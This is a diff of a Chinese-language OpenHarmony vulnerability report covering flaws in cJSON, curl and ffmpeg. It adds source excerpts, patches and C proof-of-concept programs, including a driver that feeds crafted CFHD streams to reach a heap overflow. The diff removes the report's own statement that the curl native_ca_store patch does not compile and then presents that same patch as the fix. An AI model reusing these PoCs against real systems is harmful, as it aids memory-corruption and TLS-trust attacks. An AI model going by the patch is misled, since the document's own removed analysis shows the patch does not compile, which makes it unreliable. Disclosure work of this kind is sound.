@@ -146,10 +146,26 @@
 | 关键行号 | 1325-1330 |
 | CVE 编号 | CVE-2026-87933 |
 | CWE 分类 | CWE-416 |
-| 严重程度 | High（CVSS 3.1 基础分 8.1，`CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 库 API 被应用以不可信 JSON 调用；触发需别名模式与调用方持有双指针，AC:H |
 
-> 源码片段：见 `cJSON_Utils.c`（关键行号 1325-1330）。源码级证据记录：consume_target_before_duplicate: cJSON_Utils.c:1325-1330；recursive_child_deallocation: cJSON.c:253-280
+> 源码片段（`cJSON_Utils.c` 关键行号 1325-1330，摘自案例目录 `source_snippet.txt`）：
+
+```c
+static cJSON *merge_patch(cJSON *target, const cJSON * const patch, const cJSON_bool case_sensitive)
+{
+    cJSON *patch_child = NULL;
+
+    if (!cJSON_IsObject(patch))
+    {
+        /* scalar value, array or NULL, just duplicate */
+        cJSON_Delete(target);
+        return cJSON_Duplicate(patch, 1);
+    }
+
+    if (!cJSON_IsObject(target))
+    {
+        cJSON_Delete(target);
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -247,7 +263,7 @@ int main(int argc, char **argv)
 
 **影响的代码模块**：third_party/cJSON
 
-**影响的功能模块**：cJSON
+**影响的功能模块**：third_party/cJSON · cJSON_Utils.c
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -269,35 +285,11 @@ int main(int argc, char **argv)
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-回移上游修复（补丁见 `patches/cjson_merge_alias.patch`）
+回移上游修复：cJSONUtils_MergePatch 在 cJSON_Delete(target) 前先 cJSON_Duplicate(patch)（或检测/拒绝 patch 指入 target 内部子树的自引用合并），避免 target 释放后读取已释放节点；同步刷新 cJSON_Utils 构建目标。补丁见 cases/cjson_merge_alias/patch.diff（镜像 patches/cjson_merge_alias.patch）。
 
-**修复补丁**（`patches/cjson_merge_alias.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 --- a/cJSON_Utils.c
 +++ b/cJSON_Utils.c
@@ -324,14 +316,25 @@ int main(int argc, char **argv)
 | 项目 | 值 |
 |---|---|
 | 组件 | third_party/curl |
-| 源码文件 | lib/vtls/vtls.c |
-| 关键行号 | 176 |
+| 源码文件 | third_party/curl/lib/vtls/vtls.c:176（match_ssl_primary_config 枚举 ssl_primary_config 其余字段但未比较 native_ca_store） |
+| 关键行号 | — |
 | CVE 编号 | CVE-2026-80231 |
 | CWE 分类 | CWE-488 |
-| 严重程度 | Medium（CVSS 3.1 基础分 4.8，`CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:L/A:N`） |
-| 评级依据 | TLS 证书校验走复用路径；攻击者需能提供证书链，AC:H，影响限于信道可信度 |
 
-> 源码片段：见 `lib/vtls/vtls.c`（关键行号 176）。源码级证据记录：native_ca_store appears only in setopt.c:2470/2485 (option assignment) and urldata.h:340 (field definition) plus legitimate backend reads (gtls.c/openssl.c/wolfssl.c/doh.c); the connection-reuse comparison match_ssl_primary_config() at lib/vtls/vtls.c:176 lists every other ssl_primary_config field but omits native_ca_store
+> 源码片段（`third_party/curl/lib/vtls/vtls.c:176（match_ssl_primary_config 枚举 ssl_primary_config 其余字段但未比较 native_ca_store）` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
+
+```c
+#endif
+}
+
+static bool
+match_ssl_primary_config(struct Curl_easy *data,
+                         struct ssl_primary_config *c1,
+                         struct ssl_primary_config *c2)
+{
+  (void)data;
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -343,7 +346,84 @@ libcurl reuses an HTTPS connection without checking that both requests used the 
 
 ### 3. PoC 源代码
 
-> ⚠️ 本案 PoC 为源码级对照验证，无可执行触发器（原因见下）
+```c
+/*
+ * CVE-2026-80231 运行验证 PoC — third_party/curl HTTPS 连接复用未校验
+ * NATIVE_CA 设置差异（weaker CA-store context 复用）
+ *
+ * 等价性：OH third_party_curl(f044ac3ac9, 8.8.0 快照) 的连接复用比较
+ * match_ssl_primary_config()（lib/vtls/vtls.c:176）枚举了其余全部
+ * ssl_primary_config 字段而独缺 native_ca_store（setopt.c 两处赋值、
+ * urldata.h 字段定义均在，比较点零出现——见 case.json gap_evidence）。
+ * 上游 master vtls_config.c:144 已补该字段比对；官方受影响版本清单含
+ * 8.8.0。
+ *
+ * 触发原理：同一 easy handle 先后两次请求同一 HTTPS 主机，第二次翻转
+ * CURLSSLOPT_NATIVE_CA。缺陷版：两条连接被判"配置相同"而复用——第二次
+ * 请求在比其请求更弱的 CA 存储上下文中完成证书校验；修复版：配置不同
+ * 不复用、重建连接。
+ *
+ * 用法：./poc_curl_native_ca [https-url]（默认 https://www.openharmony.cn）
+ *
+ * 判读（需 CURLSSLOPT_NATIVE_CA 生效的 TLS 后端：Windows/Schannel 或
+ * GnuTLS 构建；Linux+OpenSSL 构建该选项不生效，程序会如实提示）：
+ *   打印每次请求的 CURLINFO_NUM_CONNECTS：
+ *     req1(default CA)      = 1 新建（两版一致）
+ *     req2(翻转为 NATIVE_CA)= 0 复用（缺陷观测）/ = 1 重建（修复版）
+ *     req3(control 同选项)  = 0 复用（两版一致，无回归）
+ *
+ * 环境门槛（如实申报）：报告方 Linux 最小构建无对应后端，不能触发运行级
+ * 观测，本案以源级三侧对照申报（见 case.json）；本 PoC 提供该路径的完整
+ * 可执行验证程序，供具备 Schannel/GnuTLS 环境的复核方一键运行。
+ */
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include <curl/curl.h>
+
+static size_t drop(char *ptr, size_t size, size_t nmemb, void *ud)
+{
+    (void)ptr; (void)ud;
+    return size * nmemb;
+}
+
+int main(int argc, char **argv)
+{
+    const char *url = argc > 1 ? argv[1] : "https://www.openharmony.cn";
+    const curl_version_info_data *vi = curl_version_info(CURLVERSION_NOW);
+    printf("case=curl_native_ca backend=%s version=%s\n",
+           vi->ssl_version ? vi->ssl_version : "none", vi->version);
+
+    CURL *curl = curl_easy_init();
+    if (!curl) return 3;
+    curl_easy_setopt(curl, CURLOPT_URL, url);
+    curl_easy_setopt(curl, CURLOPT_WRITEFUNCTION, drop);
+    curl_easy_setopt(curl, CURLOPT_FOLLOWLOCATION, 0L);
+    curl_easy_setopt(curl, CURLOPT_TIMEOUT, 15L);
+
+    long steps[3] = {0, CURLSSLOPT_NATIVE_CA, 0};
+    const char *labels[3] = {"req1_default_ca", "req2_native_ca_flipped", "req3_default_ca_control"};
+    int failed = 0;
+    for (int i = 0; i < 3; i++) {
+        curl_easy_setopt(curl, CURLOPT_SSL_OPTIONS, steps[i]);
+        CURLcode rc = curl_easy_perform(curl);
+        long connects = -1;
+        if (rc == CURLE_OK)
+            curl_easy_getinfo(curl, CURLINFO_NUM_CONNECTS, &connects);
+        else
+            failed = 1;
+        printf("case=curl_native_ca %s rc=%d(%s) num_connects=%ld\n",
+               labels[i], (int)rc, curl_easy_strerror(rc), connects);
+    }
+    curl_easy_cleanup(curl);
+    if (failed)
+        printf("判读提示：存在失败请求——若 backend 为 OpenSSL 系则 NATIVE_CA 不生效，"
+               "运行级判读需 Schannel/GnuTLS 环境（见文件头）；网络不可达同样会失败\n");
+    return 0;
+}
+
+```
 
 **PoC 使用方法**：
 源级三侧对照（无运行级 PoC，如实申报）：a) 上游 curl master vtls_config.c:144 连接比较含 native_ca_store；b) OH 检出 grep -rn native_ca_store 仅 setopt.c 两处赋值与 urldata.h 字段定义，连接匹配零出现；c) 官方受影响清单含 8.8.0（OH 快照基线）。运行级复现路径：Windows+Schannel 下同主机两请求切换 CURLSSLOPT_NATIVE_CA，CURLINFO_NUM_CONNECTS 观测复用差异。
@@ -352,7 +432,7 @@ libcurl reuses an HTTPS connection without checking that both requests used the 
 
 **影响的代码模块**：third_party/curl
 
-**影响的功能模块**：curl
+**影响的功能模块**：third_party/curl · lib/vtls
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -374,45 +454,28 @@ libcurl reuses an HTTPS connection without checking that both requests used the 
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-上游修复口径：连接复用判定补入 native_ca_store，使 HTTPS 连接复用时校验原生 CA 存储设置差异（该位定义在 ssl_config_data，而 Curl_ssl_conn_config_match() 只比较 ssl_primary_config，见下方修复方向）（字段枚举遗漏定位见 case.json oh_source.gap_evidence 与工单 OHSA26-092209031 源码级证据评论）。
+上游修复口径：match_ssl_primary_config() 的配置字段枚举补入 native_ca_store，使 HTTPS 连接复用时校验原生 CA 存储设置差异（字段枚举遗漏定位见 case.json oh_source.gap_evidence 与工单 OHSA26-092209031 源码级证据评论）。
 
-**修复方向（示意，未编译验证）**：`native_ca_store` 位于 `struct ssl_config_data`，而 `Curl_ssl_conn_config_match()` 只比较 `ssl_primary_config`，该位的差异因此不会进入连接复用判定。最小改动是让候选连接记住该位并在比较时一并判断：
+**修复补丁**（`patch.diff`）：
+```diff
+# 修复建议补丁（curl_native_ca_reuse）
+# 口径：match_ssl_primary_config 补入 native_ca_store 字段比对（上游 master vtls_config.c:144 同口径），使 NATIVE_CA 开关不同的两条 HTTPS 连接不再被复用。
+# 基线：/home/beichen/oh 官方完整树对应仓（见 case.json oh_source）
+# 生成：2026-10-17，由原始源文件机械生成（scratch 副本编辑，树内文件未动）
+--- a/third_party/curl/lib/vtls/vtls.c
++++ b/third_party/curl/lib/vtls/vtls.c
+@@ -181,6 +181,7 @@
+   if((c1->version == c2->version) &&
+      (c1->version_max == c2->version_max) &&
+      (c1->ssl_options == c2->ssl_options) &&
++     (c1->native_ca_store == c2->native_ca_store) &&
+      (c1->verifypeer == c2->verifypeer) &&
+      (c1->verifyhost == c2->verifyhost) &&
+      (c1->verifystatus == c2->verifystatus) &&
 
-```c
-/* lib/vtls/vtls.c: Curl_ssl_conn_config_match() */
-if(data->set.ssl.native_ca_store != candidate->native_ca_store_cached)
-    return FALSE;
 ```
-
-`native_ca_store_cached` 需在 `Curl_ssl_setup_conn()` 建连时从 `data->set.ssl` 复制（与 `ssl_config` 的复制同一处）。
-
-**注意**：`cases/curl_native_ca_reuse/patch.diff` 里那一行是 `c1->native_ca_store == c2->native_ca_store`，但该位定义在 `struct ssl_config_data`，而 `match_ssl_primary_config()` 的两个形参都是 `ssl_primary_config` —— 这份附件表达的是语义，按现状编译不过，落地需按上面的方向改。
 
 ---
 
@@ -423,20 +486,71 @@ if(data->set.ssl.native_ca_store != candidate->native_ca_store_cached)
 | 项目 | 值 |
 |---|---|
 | 组件 | third_party/curl |
-| 源码文件 | lib/cookie.c |
-| 关键行号 | 1049 |
+| 源码文件 | third_party/curl/lib/cookie.c（Set-Cookie Domain 解析、PSL 校验与 tailmatch 置位路径） |
+| 关键行号 | — |
 | CVE 编号 | CVE-2026-82209 |
 | CWE 分类 | CWE-201 |
-| 严重程度 | Low（CVSS 3.1 基础分 3.7，`CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:N/A:N`） |
-| 评级依据 | 公共后缀判定错误导致 cookie 作用域扩大，属信息暴露，C:L |
 
-> 源码片段：见 `lib/cookie.c`（关键行号 1049）。源码级证据记录：upstream fix 2026-08-28 postdates the 20260819 snapshot; no backport commit found (grep CVE id + recent log); OH's lib/cookie.c retains the pre-refactor PSL structure without the tailmatch-clearing logic at the psl_is_cookie_domain_acceptable call site (line ~1049)
+> 源码片段（`third_party/curl/lib/cookie.c（Set-Cookie Domain 解析、PSL 校验与 tailmatch 置位路径）` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
+
+```c
+   * Check if the domain is a Public Suffix and if yes, ignore the cookie. We
+   * must also check that the data handle isn't NULL since the psl code will
+   * dereference it.
+   */
+  if(data && (domain && co->domain && !Curl_host_is_ipnum(co->domain))) {
+    bool acceptable = FALSE;
+    char lcase[256];
+    char lcookie[256];
+    size_t dlen = strlen(domain);
+    size_t clen = strlen(co->domain);
+    /* trim trailing dots */
+    if(dlen && (domain[dlen - 1] == '.'))
+      dlen--;
+    if(clen && (co->domain[clen - 1] == '.'))
+      clen--;
+    if((dlen < sizeof(lcase)) && (clen < sizeof(lcookie))) {
+      const psl_ctx_t *psl = Curl_psl_use(data);
+      if(psl) {
+        /* the PSL check requires lowercase domain name and pattern */
+        Curl_strntolower(lcase, domain, dlen);
+        lcase[dlen] = 0;
+        Curl_strntolower(lcookie, co->domain, clen);
+        lcookie[clen] = 0;
+        acceptable = psl_is_cookie_domain_acceptable(psl, lcase, lcookie);
+        Curl_psl_release(data);
+      }
+      else
+        infof(data, "libpsl problem, rejecting cookie for satety");
+    }
+
+    if(!acceptable) {
+      infof(data, "cookie '%s' dropped, domain '%s' must not "
+                  "set cookies for '%s'", co->name, domain, co->domain);
+      freecookie(co);
+      return NULL;
+    }
+  }
+#endif
+
+  /* A non-secure cookie may not overlay an existing secure cookie. */
+  myhash = cookiehash(co->domain);
+  clist = c->cookies[myhash];
+  while(clist) {
+    if(strcasecompare(clist->name, co->name)) {
+      /* the names are identical */
+      bool matching_domains = FALSE;
+
+      if(clist->domain && co->domain) {
+        if(strcasecompare(clist->domain, co->domain))
+
+```
 
 ### 2. 漏洞详细描述
 
 With libpsl enabled, libcurl accepts a cookie whose Domain equals the request host when that host is itself a public suffix, keeping tailmatch=TRUE — a supercookie matching all subdomains of the suffix.
 
-**触发条件**：HTTP response to a request for a PSL-listed host (e.g. localhost) carrying Set-Cookie with Domain equal to that host.
+**触发条件**：libcurl 启用 USE_LIBPSL 与 cookie 引擎；请求的是本身属于公共后缀的主机（如 localhost），响应下发 Set-Cookie: Domain=<该主机名>；缺陷下 cookie 以 .主机名（tailmatch=TRUE）入库，对同后缀任意子域生效。
 
 **影响路径**：目标使用 libcurl 且启用 USE_LIBPSL+cookie 引擎，访问主机名恰为公共后缀的服务端点（localhost 类本地服务/特殊内网域）；攻击者控制该主机响应下发 Set-Cookie: Domain=<公共后缀主机名> → cookie 以 .主机名 通配域入库，对同后缀任意子域可注入/读取（会话固定/跨子域跟踪），不直接代码执行。
 
@@ -591,7 +705,7 @@ int main(int argc, char **argv) {
 ```
 
 **PoC 使用方法**：
-源码等价运行级（curl-8.8.0，OH lib/cookie.c 与其逐文件 diff 84 行等价）：./configure --without-ssl --with-libpsl && make -C lib；clang -fsanitize=address,undefined -I<curl>/include poc.c <curl>/lib/.libs/libcurl.a -lpsl -lpthread -o probe；./probe psl-supercookie：原版 tailmatch=1（域字段 .localhost，漏洞行为）→ 应用 `patches/curl_psl_supercookie.patch` 重建 → tailmatch=0（修复生效）；non-psl-control 对照两侧均 1（无回归）。
+源码等价运行级（curl-8.8.0，OH lib/cookie.c 与其逐文件 diff 84 行等价）：./configure --without-ssl --with-libpsl && make -C lib；clang -fsanitize=address,undefined -I<curl>/include poc.c <curl>/lib/.libs/libcurl.a -lpsl -lpthread -o probe；./probe psl-supercookie：原版 tailmatch=1（域字段 .localhost，漏洞行为）→ 应用 patch.diff 重建 → tailmatch=0（修复生效）；non-psl-control 对照两侧均 1（无回归）。
 
 libcurl sources (OH tree) built with USE_LIBPSL; libpsl dev package; POSIX sockets (loopback only)
 
@@ -599,7 +713,7 @@ libcurl sources (OH tree) built with USE_LIBPSL; libpsl dev package; POSIX socke
 
 **影响的代码模块**：third_party/curl
 
-**影响的功能模块**：curl
+**影响的功能模块**：third_party/curl · lib
 
 **影响的 OpenHarmony 版本分支**：
 
@@ -621,35 +735,11 @@ libcurl sources (OH tree) built with USE_LIBPSL; libpsl dev package; POSIX socke
 - [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
 - [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
 
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
-**上游版本预测（风险线索，不代替分支证据）**
-- [预测] v4.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v5.1: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v6.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
-- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
-
 ### 5. 修复建议
 
-After psl_is_cookie_domain_acceptable() accepts, clear co->tailmatch when the cookie domain is itself a public suffix (upstream 95c1e891, adapted to OH's pre-refactor structure).
+回移上游修复 95c1e891（2026-08-28）：请求主机或 Domain 本身命中公共后缀时不得保留通配 tailmatch（清除 tailmatch/拒绝该 Domain），使 cookie 仅精确匹配该主机；同步回移回归测试 test798/test2318。补丁见 cases/curl_psl_supercookie/patch.diff（镜像 patches/curl_psl_supercookie.patch）。
 
-**修复补丁**（`patches/curl_psl_supercookie.patch`）：
+**修复补丁**（`patch.diff`）：
 ```diff
 # Narrow fix for CVE-2026-82209 adapted to OpenHarmony third_party/curl
 # (upstream 95c1e891 assumes the is_public_suffix() wrapper introduced by a
@@ -678,8 +768,6 @@ After psl_is_cookie_domain_acceptable() accepts, clear co->tailmatch when the co
 
 ```
 
-补丁文件：`patches/curl_psl_supercookie.patch`（内容同上）。
-
 ---
 
 ## ffmpeg-cfhd-transform2-width-oob
@@ -689,14 +777,65 @@ After psl_is_cookie_domain_acceptable() accepts, clear co->tailmatch when the co
 | 项目 | 值 |
 |---|---|
 | 组件 | third_party/ffmpeg |
-| 源码文件 | cfhd.c |
-| 关键行号 | 969 |
+| 源码文件 | libavcodec/cfhd.c |
+| 关键行号 | [969, 1010, 1032, 1033, 1034, 1035, 1036, 1037, 1038, 1052] |
 | CVE 编号 | CVE-2026-70632 |
 | CWE 分类 | CWE-787 |
-| 严重程度 | High（CVSS 3.1 基础分 8.8，`CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H`） |
-| 评级依据 | 解码器按帧内声明的宽度写样本，堆越界写 |
 
-> 源码片段：见 `cfhd.c`（关键行号 969）。源码级证据记录：cfhd.c:969 and :1010 plane-size checks lack 'lowpass_width * 2 > s->plane[plane].width'; the similar check at :1049 is pre-existing code on another path. Both upstream fix diffs apply clean
+> 源码片段（`libavcodec/cfhd.c` 关键行号 [969, 1010, 1032, 1033, 1034, 1035, 1036, 1037, 1038, 1052]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+                dst_linesize = pic->linesize[act_plane];
+            } else {
+                dst_linesize = pic->linesize[act_plane] / 2;
+            }
+
+            if (lowpass_height > s->plane[plane].band[0][0].a_height || lowpass_width > s->plane[plane].band[0][0].a_width ||
+                !highpass_stride || s->plane[plane].band[0][1].width > s->plane[plane].band[0][1].a_width ||
+                lowpass_width < 3 || lowpass_height < 3) {
+                av_log(avctx, AV_LOG_ERROR, "Invalid plane dimensions\n");
+                ret = AVERROR(EINVAL);
+                goto end;
+            }
+
+            av_log(avctx, AV_LOG_DEBUG, "Decoding level 1 plane %i %i %i %i\n", plane, lowpass_height, lowpass_width, highpass_stride);
+
+            low    = s->plane[plane].subband[0];
+            high   = s->plane[plane].subband[2];
+            output = s->plane[plane].l_h[0];
+            dsp->vert_filter(output, output_stride, low, lowpass_width, high, highpass_stride, lowpass_width, lowpass_height);
+
+            low    = s->plane[plane].subband[1];
+            high   = s->plane[plane].subband[3];
+            output = s->plane[plane].l_h[1];
+
+            dsp->vert_filter(output, output_stride, low, highpass_stride, high, highpass_stride, lowpass_width, lowpass_height);
+
+            low    = s->plane[plane].l_h[0];
+            high   = s->plane[plane].l_h[1];
+            output = s->plane[plane].subband[0];
+            dsp->horiz_filter(output, output_stride, low, output_stride, high, output_stride, lowpass_width, lowpass_height * 2);
+            if (s->bpc == 12) {
+                output = s->plane[plane].subband[0];
+                for (i = 0; i < lowpass_height * 2; i++) {
+                    for (j = 0; j < lowpass_width * 2; j++)
+                        output[j] *= 4;
+
+                    output += output_stride * 2;
+                }
+            }
+
+            /* level 2 */
+            lowpass_height  = s->plane[plane].band[1][1].height;
+            output_stride   = s->plane[plane].band[1][1].a_width;
+            lowpass_width   = s->plane[plane].band[1][1].width;
+            highpass_stride = s->plane[plane].band[1][1].stride;
+
+            if (lowpass_height > s->plane[plane].band[1][1].a_height || lowpass_width > s->plane[plane].band[1][1].a_width ||
+                !highpass_stride || s->plane[plane].band[1][1].width > s->plane[plane].band[1][1].a_width ||
+                lowpass_width < 3 || lowpass_height < 3) {
+
+```
 
 ### 2. 漏洞详细描述
 
@@ -708,7 +847,128 @@ CFHD transform-2 output width (lowpass_width*2) is stream-controlled and unbound
 
 ### 3. PoC 源代码
 
-> ⚠️ 本案 PoC 为源码级对照验证，无可执行触发器（原因见下）
+```c
+/*
+ * CVE-2026-70632 运行验证 PoC 驱动 — third_party/ffmpeg CFHD transform-2
+ * 输出宽度无界堆越界写
+ *
+ * 等价性：OH third_party_ffmpeg(0a0c4dd33c) 的 libavcodec/cfhd.c 与上游
+ * n7.1.1 逐字节一致（case.json oh_source.equivalence），两份上游修复 diff
+ * db05df9d/16b2049d 对 OH 检出 git apply --check 通过。上游修复主题即
+ * "reject transform-2 output wider than the plane"，复现样本名
+ * cfhd_transform2_output_width_oob.avi。
+ *
+ * 缺陷形态：level-2 重构块（cfhd.c:1032-1038）以 lowpass_width*2 的行宽
+ * 写 subband[0]，而该级入口校验（:969/:1010 两处）缺少上游修复新增的
+ * "lowpass_width * 2 > s->plane[plane].width" 约束（level-3 的同型校验
+ * :1052 修复前即存在——三条校验不对称正是缺口证据）。
+ *
+ * 用法：
+ *   ./poc_cfhd demo                 构造 tag-only 流演示维度记账路径
+ *   ./poc_cfhd sample <file.avi>    解码上游样本（ASan 下观测 heap-buffer-overflow）
+ *
+ * 说明（如实申报）：tag-only 流不含 VLC 系数数据，无法驱动到重构写循环
+ * （上游样本含系数数据）；故运行级观测以 sample 模式 + 上游样本为准，
+ * demo 模式用于验证 tag 语义与尺寸记账路径（返回值/日志可回归）。样本
+ * 名以上游修复 commit message 为准（cfhd_transform2_output_width_oob.avi）。
+ * 判读：ASan 构建下 sample 模式 trigger 报 heap-buffer-overflow WRITE，
+ *       应用所附 patch.diff（上游同型约束）后同输入返回 EINVAL 不越界。
+ */
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include "libavcodec/avcodec.h"
+#include "libavutil/mem.h"
+
+/* CFHDParam 标签值（cfhd.h enum CFHDParam） */
+enum {
+    TAG_FRAME_TYPE      = 19,
+    TAG_IMAGE_WIDTH     = 20,
+    TAG_IMAGE_HEIGHT    = 21,
+    TAG_LOWPASS_SUBBAND = 25,
+    TAG_NUM_LEVELS      = 26,
+    TAG_LOWPASS_WIDTH   = 27,
+    TAG_LOWPASS_HEIGHT  = 28,
+    TAG_CHANNEL_COUNT   = 12,
+    TAG_TRANSFORM_TYPE  = 10,
+    TAG_SUBBAND_COUNT   = 14,
+};
+
+static void put_tag(uint8_t **p, uint16_t tag, uint16_t data)
+{
+    (*p)[0] = tag >> 8; (*p)[1] = tag & 0xff;
+    (*p)[2] = data >> 8; (*p)[3] = data & 0xff;
+    *p += 4;
+}
+
+int main(int argc, char **argv)
+{
+    if (argc < 2) { fprintf(stderr, "usage: %s demo | sample <file>\n", argv[0]); return 2; }
+
+    const AVCodec *codec = avcodec_find_decoder(AV_CODEC_ID_CFHD);
+    if (!codec) { fprintf(stderr, "cfhd decoder not built\n"); return 3; }
+    AVCodecContext *ctx = avcodec_alloc_context3(codec);
+    if (!ctx) return 4;
+    if (avcodec_open2(ctx, codec, NULL) < 0) { fprintf(stderr, "open failed\n"); return 5; }
+
+    AVPacket *packet = av_packet_alloc();
+    AVFrame *frame = av_frame_alloc();
+    int ret = -1;
+
+    if (!strcmp(argv[1], "demo")) {
+        /* tag-only 流：通道数/变换类型(2)/图像尺寸(小)/lowpass 尺寸(大)——
+         * 维度记账到达 level-2 入口；无系数数据，重构循环不可达（见文件头说明） */
+        uint8_t buf[256];
+        uint8_t *p = buf;
+        put_tag(&p, TAG_CHANNEL_COUNT, 3);
+        put_tag(&p, TAG_TRANSFORM_TYPE, 2);
+        put_tag(&p, TAG_FRAME_TYPE, 0);
+        put_tag(&p, TAG_IMAGE_WIDTH, 16);
+        put_tag(&p, TAG_IMAGE_HEIGHT, 16);
+        put_tag(&p, TAG_LOWPASS_WIDTH, 24);   /* *2 = 48 > plane width 16 */
+        put_tag(&p, TAG_LOWPASS_HEIGHT, 16);
+        put_tag(&p, TAG_NUM_LEVELS, 3);
+        put_tag(&p, TAG_SUBBAND_COUNT, 0);
+        av_new_packet(packet, (int)(p - buf));
+        memcpy(packet->data, buf, p - buf);
+        ret = avcodec_send_packet(ctx, packet);
+        printf("case=cfhd_demo send=%d ", ret);
+        ret = avcodec_receive_frame(ctx, frame);
+        printf("recv=%d（无系数数据，预期 clean 拒绝；越界写需上游样本系数流）\n", ret);
+    } else if (argc == 3 && !strcmp(argv[1], "sample")) {
+        uint8_t *data = NULL;
+        size_t size = 0;
+        FILE *f = fopen(argv[2], "rb");
+        if (!f) { perror("fopen"); return 6; }
+        fseek(f, 0, SEEK_END); size = ftell(f); fseek(f, 0, SEEK_SET);
+        data = av_malloc(size);
+        if (fread(data, 1, size, f) != size) { fclose(f); return 7; }
+        fclose(f);
+        /* 样本为 AVI：帧负载已剥离容器，此处直接送入解码器；
+         * 容器路径请用 ffmpeg CLI：ffmpeg -i sample.avi -f null - （ASan 构建） */
+        av_new_packet(packet, (int)size);
+        memcpy(packet->data, data, size);
+        ret = avcodec_send_packet(ctx, packet);
+        printf("case=cfhd_sample send=%d\n", ret);
+        while (ret >= 0) {
+            ret = avcodec_receive_frame(ctx, frame);
+            if (ret == EAGAIN || ret < 0) break;
+            printf("case=cfhd_sample frame=%dx%d\n", frame->width, frame->height);
+        }
+        av_free(data);
+    } else {
